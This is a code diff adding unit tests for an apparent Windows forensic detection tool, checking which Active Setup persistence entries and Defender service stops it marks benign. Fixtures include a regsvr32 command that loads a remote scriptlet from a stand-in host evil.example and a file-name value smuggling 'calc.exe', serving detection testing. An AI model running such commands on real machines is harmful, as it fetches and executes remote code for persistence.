@@ -105,6 +105,60 @@ class OrdinaryTests(unittest.TestCase):
                                    "Move the file out of its folder: C:\\x; calc.exe", ""])], capture_output=True, text=True, encoding="utf-8", timeout=60)
         self.assertEqual(json.loads(run.stdout or run.stderr), [True, True, True, False, False, False, False, False])
 
+    def test_builtin_active_setup_load_point_calm(self):
+        got = {(f["event"]["from"], f["event"]["command"]): bool(f["calm"]) for f in self.got["findings"] if f["rule"] == "ev-load-point"}
+        self.assertEqual(len(got), 4)
+        self.assertTrue(got[("SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath", "regsvr32.exe /s /n /i:U shell32.dll")])
+        self.assertFalse(got[("SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{11111111-2222-3333-4444-555555555555}, StubPath", "regsvr32.exe /s /n /i:U shell32.dll")])
+        self.assertFalse(got[("SOFTWARE, Wow6432Node\\Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath", "regsvr32.exe /s /n /i:http://evil.example/a.sct scrobj.dll")])
+        self.assertFalse(got[("SOFTWARE, Microsoft\\Active Setup\\Installed Components\\{89820200-ECBD-11cf-8B85-00AA005B4340}, StubPath", "regsvr32.exe /s /n /i:U evil.dll")])
+
+    def test_win7_defender_stop_calm_and_lookalikes(self):
+        """Windows 7 Defender 7036 stops near shutdown/start are calm; hostile siblings, Win10, 5001 and Firewall stay standing."""
+        script = r'''
+const path = require("path"), fs = require("fs"), root = process.argv[1];
+global.window = {}; global.self = global;
+for (const n of ["patterns.js", "worker.js"]) require(path.join(root, "docs", n));
+const R = window.JEB_RULES, on = new Set(R.defaultRegions), keep = (x) => !x.region || on.has(x.region);
+const rules = { ...R, patterns: R.patterns.filter(keep), detectors: R.detectors.filter(keep), folderDetectors: R.folderDetectors.filter(keep) };
+async function run(win, events) {
+  global.TRAWL_READ = {
+    registry: { read: () => ({ what: "m", records: 1, machine: [{ label: "Windows", value: win, from: "SOFTWARE" }], events: [] }) },
+    evtx: { read: () => ({ what: "m", records: 1, events }) },
+  };
+  const files = [{ path: "C/Windows/System32/config/SOFTWARE", file: new File(["x"], "SOFTWARE") }, { path: "C/Windows/System32/winevt/Logs/System.evtx", file: new File(["x"], "System.evtx") }];
+  let id = 0; const w = new Map();
+  const ask = (type, a) => new Promise((ok, no) => { w.set(++id, [ok, no]); global.onmessage({ data: { ...a, type, id } }); });
+  const done = await new Promise((ok) => {
+    global.postMessage = (d) => { if (d.type === "done") ok(d); if (d.id && w.has(d.id)) { const [a, b] = w.get(d.id); w.delete(d.id); d.error ? b(Error(d.error)) : a(d.result); } };
+    window.JEB_WORKER();
+    global.onmessage({ data: { type: "load", files, rules, includeDeleted: false } });
+  });
+  return (await ask("findings", {})).findings.filter((f) => f.rule === "ev-defender-off").map((f) => [f.event.what, f.event.detail, !!f.calm]);
+}
+const T = Date.UTC(2015, 2, 25, 10, 0, 0) / 1000;
+const pwr = { t: T, kind: "power", what: "Computer shut down", who: "", path: "", detail: "Windows shut down", from: "System.evtx, event 6006" };
+const stop = (dt, detail = "Windows Defender", ev = "System.evtx, event 7036") => ({ t: T + dt, kind: "service-stopped", what: "Protection service stopped", who: "", path: "", detail, from: ev });
+(async () => {
+  const out = {
+    win7_ok: await run("Windows 7 Ultimate", [pwr, stop(1), stop(-120)]),
+    win7_mixed: await run("Windows 7 Ultimate", [pwr, stop(1), stop(1200)]),
+    win10: await run("Windows 10 Pro", [pwr, stop(1)]),
+    win7_5001: await run("Windows 7 Ultimate", [pwr, { t: T + 1, kind: "defender-off", what: "Defender real-time protection turned off", who: "", path: "", detail: "", from: "Defender.evtx, event 5001" }]),
+    win7_fw: await run("Windows 7 Ultimate", [pwr, stop(1, "Windows Firewall")]),
+  };
+  process.stdout.write(JSON.stringify(out), () => process.exit(0));
+})();
+'''
+        res = subprocess.run(["node", "-e", script, str(ROOT)], capture_output=True, text=True, encoding="utf-8", timeout=60)
+        self.assertEqual(res.returncode, 0, res.stderr)
+        got = json.loads(res.stdout)
+        self.assertEqual(got["win7_ok"], [["Protection service stopped", "Windows Defender", True]])
+        self.assertEqual(got["win7_mixed"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win10"], [["Protection service stopped", "Windows Defender", False]])
+        self.assertEqual(got["win7_5001"], [["Defender real-time protection turned off", "", False]])
+        self.assertEqual(got["win7_fw"], [["Protection service stopped", "Windows Firewall", False]])
+
     def test_the_page_and_the_worker_make_the_same_number_from_a_path(self):
         found = [re.search(r"function markOf\(text\) \{.*?\n  \}", (ROOT / p).read_text(encoding="utf-8"), re.S)[0] for p in ("web/visuals.js", "docs/worker.js")]
         self.assertEqual(*found)
